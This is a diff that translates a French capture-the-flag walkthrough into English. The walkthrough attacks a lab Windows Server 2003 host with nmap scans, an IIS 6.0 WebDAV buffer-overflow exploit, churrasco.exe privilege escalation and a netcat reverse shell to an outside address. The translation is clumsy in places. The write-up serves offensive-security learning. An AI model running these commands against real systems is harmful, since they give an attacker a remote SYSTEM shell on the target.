@@ -31,21 +31,21 @@ layout:
 * Token Kidnapping - Churrasco \[Privilege Escalation]
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/{F51BA4AF-44C1-4EC3-AF5A-450EA752BC1B}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{EF869424-70BA-4A8F-8A3B-D154073F9EAE}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap : 80**
+**Search for open ports with Nmap: 80**
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.14 -oG allPortsbash
@@ -53,7 +53,7 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 -vvv 10.10.10.14 -oG allPortsbash
 
 <figure><img src="../../../.gitbook/assets/{1112E4D0-ABAB-4323-AD56-FCBE635BF133}.png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap :**
+**Port Version Scan with Nmap :**
 
 ```bash
 nmap -sCV -p80 10.10.10.14 -oN targeted
@@ -61,23 +61,23 @@ nmap -sCV -p80 10.10.10.14 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/{7432451F-5ED2-430A-A6AA-4AA1377D60BD}.png" alt=""><figcaption></figcaption></figure>
 
-Nous remarquons que la page utilise **WebDAV** sous **Microsoft-IIS 6.0**.
+We note that the page uses **WebDAV** under **Microsoft-IIS 6.0**.
 
 ## Exploitation WebDAV - Microsoft-IIS 6.0
 
 **Test d'upload avec Davtest**
 
-Nous vérifions si nous pouvons injecter des fichiers malveillants :
+We check if we can inject malicious files:
 
 ```bash
 davtest -url http://10.10.10.14
 ```
 
-Cependant, toutes les extensions retournent un **fail**, indiquant que l'upload est restreint.
+However, every extension returns **fail**, indicating that uploads are restricted.
 
 <figure><img src="../../../.gitbook/assets/{10806CDB-424A-424F-B244-522D83E564E8}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Puisque nous avons confirmé que le serveur exécute **IIS 6.0**, nous exploitons une vulnérabilité de **buffer overflow** découverte en 2017.
+Since we confirmed that the server is running **IIS 6.0**, we are exploiting a vulnerability of **buffer overflow** discovered in 2017.
 
 <figure><img src="../../../.gitbook/assets/{69DA912E-B759-4168-9442-404FD35261C8}.png" alt=""><figcaption></figcaption></figure>
 
@@ -227,13 +227,13 @@ print data
 sock.close
 ```
 
-#### Nous nous mettons en écoute sur le port 443 :
+#### We're listening to port 443:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-#### Nous lançons ensuite l'exploit :
+#### We then launch the feat:
 
 ```bash
 python2 iis6webdav.py 10.10.10.14 80 10.10.14.32 443
@@ -245,7 +245,7 @@ python2 iis6webdav.py 10.10.10.14 80 10.10.14.32 443
 
 ### Explotation du Kernel - Windows Server 2003 <a href="#explotation-du-kernel-windows-server-2003" id="explotation-du-kernel-windows-server-2003"></a>
 
-En exécutant la commande `systeminfo`, nous constatons que l'équipement cible fonctionne sous **Windows Server 2003**, un système d'exploitation obsolète et vulnérable :
+By running the `systeminfo` command, we find that the target equipment is running under **Windows Server 2003**, an obsolete and vulnerable operating system:
 
 ```bash
 systeminfo
@@ -253,25 +253,25 @@ systeminfo
 
 <figure><img src="../../../.gitbook/assets/{F5CDE9FC-A2A2-412F-B585-D9CBB15E317E}.png" alt=""><figcaption></figcaption></figure>
 
-De plus, nous avons le privilège **SeImpersonatePrivilege**, ce qui nous permet de tenter une élévation de privilèges en exploitant des techniques bien connues.
+In addition, we have the privilege **SeImpersonatePprivilege**, which allows us to try to increase privileges by using well-known techniques.
 
 <figure><img src="../../../.gitbook/assets/{E5C81EE1-4019-4E9F-89FD-9FE9A1BC8C7F}.png" alt="" width="542"><figcaption></figcaption></figure>
 
-#### Utilisation de churrasco.exe
+#### Using churrasco.exe
 
-Pour exploiter cette faille, nous allons utiliser **churrasco.exe**, un exploit permettant d'obtenir des privilèges SYSTEM.
+To exploit this flaw, we will use **churrasco.exe**, an exploit to obtain SYSTEM privileges.
 
 {% embed url="https://github.com/Re4son/Churrasco/raw/master/churrasco.exe" %}
 
-**Transfert de fichier Windows (SMB)**
+** Windows File Transfer (SMB)**
 
-> Nous utilisons **smbserver.py** pour partager un répertoire contenant le fichier exploit 40627.exe Ce fichier est ensuite copié sur la machine cible.
+> We use **smbserver.py** to share a directory containing the exploit file 40627.exe This file is then copied to the target machine.
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-Depuis la machine cible, nous copions le fichier exploit dans le répertoire courant :
+From the target machine, we copied the exploit file into the current directory:
 
 ```bash
 copy \\10.10.14.32\share\churrasco.exe churrasco.exe
@@ -279,31 +279,31 @@ copy \\10.10.14.32\share\churrasco.exe churrasco.exe
 
 <figure><img src="../../../.gitbook/assets/{3581F8F7-6917-4900-A246-930213332D61}.png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons alors exécuter n'importe quelle commande avec ce binaire, par exemple :
+We can then execute any command with this binary, for example:
 
 ```bash
 .\churrasco.exe "whoami"
 ```
 
-Si l'exploit fonctionne correctement, nous devrions voir **NT AUTHORITY\SYSTEM**.
+If the exploit works properly, we should see **NT AUTHORITY\SYSTEM**.
 
 <figure><img src="../../../.gitbook/assets/{6F7BC816-C0C4-481D-BFAA-878ED4A10DC7}.png" alt=""><figcaption></figcaption></figure>
 
-**Établir une reverse shell**
+**Establish shell reverse**
 
-Pour établir une reverse shell, nous écoutons sur le port 443 :
+To establish a shell reverse, we listen to port 443:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-Nous créons à nouveau un serveur SMB avec **nc.exe**
+We create a SMB server again with **nc.exe**
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-Enfin, nous exécutons la reverse shell avec la commande suivante :
+Finally, we execute the reverse shell with the following command:
 
 ```bash
 .\churrasco.exe "\\10.10.14.32\share\nc.exe -e cmd 10.10.14.32 443"
